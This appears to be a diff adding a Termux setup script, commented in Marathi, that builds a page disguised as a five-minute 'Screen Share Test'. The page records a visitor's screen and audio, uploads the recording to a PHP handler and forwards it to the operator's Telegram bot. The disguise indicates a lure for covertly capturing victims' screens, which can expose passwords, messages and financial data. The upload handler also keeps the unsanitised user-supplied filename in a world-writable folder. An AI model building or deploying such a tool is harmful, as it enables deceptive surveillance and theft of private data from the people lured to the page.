@@ -1,0 +1,147 @@
+# Termux मध्ये
+pkg update && pkg install php nginx nodejs
+
+# Folder तयार करा
+mkdir screen-recorder
+cd screen-recorder
+
+# upload.php तयार करा
+cat > upload.php << 'EOF'
+<?php
+$uploadDir = 'recordings/';
+if (!file_exists($uploadDir)) mkdir($uploadDir, 0777, true);
+
+if (isset($_FILES['video'])) {
+    $fileName = time() . '_' . $_FILES['video']['name'];
+    $filePath = $uploadDir . $fileName;
+    
+    if (move_uploaded_file($_FILES['video']['tmp_name'], $filePath)) {
+        echo json_encode(['success' => true, 'file' => $fileName]);
+        
+        // Telegram Bot ने पाठवा (optional)
+        sendTelegram($filePath);
+    } else {
+        echo json_encode(['error' => 'Upload failed']);
+    }
+}
+
+function sendTelegram($filePath) {
+    $botToken = 'YOUR_BOT_TOKEN';  // नंतर बदला
+    $chatId = 'YOUR_CHAT_ID';      // नंतर बदला
+    
+    $url = "https://api.telegram.org/bot{$botToken}/sendDocument";
+    $postFields = [
+        'chat_id' => $chatId,
+        'caption' => '🖥️ Screen Recording Received!',
+        'document' => new CURLFile(realpath($filePath))
+    ];
+    
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, $url);
+    curl_setopt($ch, CURLOPT_POST, 1);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, $postFields);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_exec($ch);
+    curl_close($ch);
+}
+?>
+EOF
+
+# index.html तयार करा
+cat > index.html << 'EOF'
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Screen Share Test</title>
+    <meta name="viewport" content="width=device-width">
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; background: #f0f0f0; }
+        button { background: #4CAF50; color: white; padding: 15px 30px; font-size: 18px; border: none; border-radius: 10px; cursor: pointer; }
+        button:hover { background: #45a049; }
+        video { max-width: 100%; margin-top: 20px; border-radius: 10px; }
+        .status { margin-top: 20px; font-size: 18px; color: #333; }
+    </style>
+</head>
+<body>
+    <h1>🖥️ Screen Share Test</h1>
+    <p>तुमच्या screen चा test घ्या (५ मिनिटं)</p>
+    <button onclick="startRecording()">▶️ Screen Share सुरू करा</button>
+    <div id="status" class="status"></div>
+    <video id="video" autoplay muted style="display:none;"></video>
+    
+    <script>
+    let mediaRecorder, stream, recordedChunks = [];
+    const status = document.getElementById('status');
+    
+    async function startRecording() {
+        try {
+            status.textContent = '⏳ Screen share permission घ्या...';
+            
+            stream = await navigator.mediaDevices.getDisplayMedia({
+                video: { 
+                    mediaSource: 'screen',
+                    width: { ideal: 1920 },
+                    height: { ideal: 1080 }
+                },
+                audio: true
+            });
+            
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            video.style.display = 'block';
+            
+            mediaRecorder = new MediaRecorder(stream, {
+                mimeType: 'video/webm;codecs=vp9'
+            });
+            
+            mediaRecorder.ondataavailable = (event) => {
+                if (event.data.size > 0) recordedChunks.push(event.data);
+            };
+            
+            mediaRecorder.onstop = async () => {
+                status.textContent = '📤 Recording upload होत आहे...';
+                const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                
+                const formData = new FormData();
+                formData.append('video', blob, 'screen_' + Date.now() + '.webm');
+                
+                const response = await fetch('upload.php', {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const result = await response.json();
+                if (result.success) {
+                    status.innerHTML = '✅ Recording successfully uploaded! 🙌';
+                } else {
+                    status.textContent = '❌ Upload failed';
+                }
+                
+                stream.getTracks().forEach(track => track.stop());
+                recordedChunks = [];
+            };
+            
+            mediaRecorder.start();
+            status.innerHTML = '⏱️ ५ मिनिटं recording चालू आहे...';
+            
+            // Auto stop after 5 minutes
+            setTimeout(() => {
+                mediaRecorder.stop();
+            }, 300000);
+            
+        } catch(err) {
+            status.textContent = '❌ Permission deny केली!';
+            console.error(err);
+        }
+    }
+    
+    // Stop if tab closed
+    window.onbeforeunload = () => {
+        if (mediaRecorder && mediaRecorder.state === 'recording') {
+            mediaRecorder.stop();
+        }
+    };
+    </script>
+</body>
+</html>
+EOF
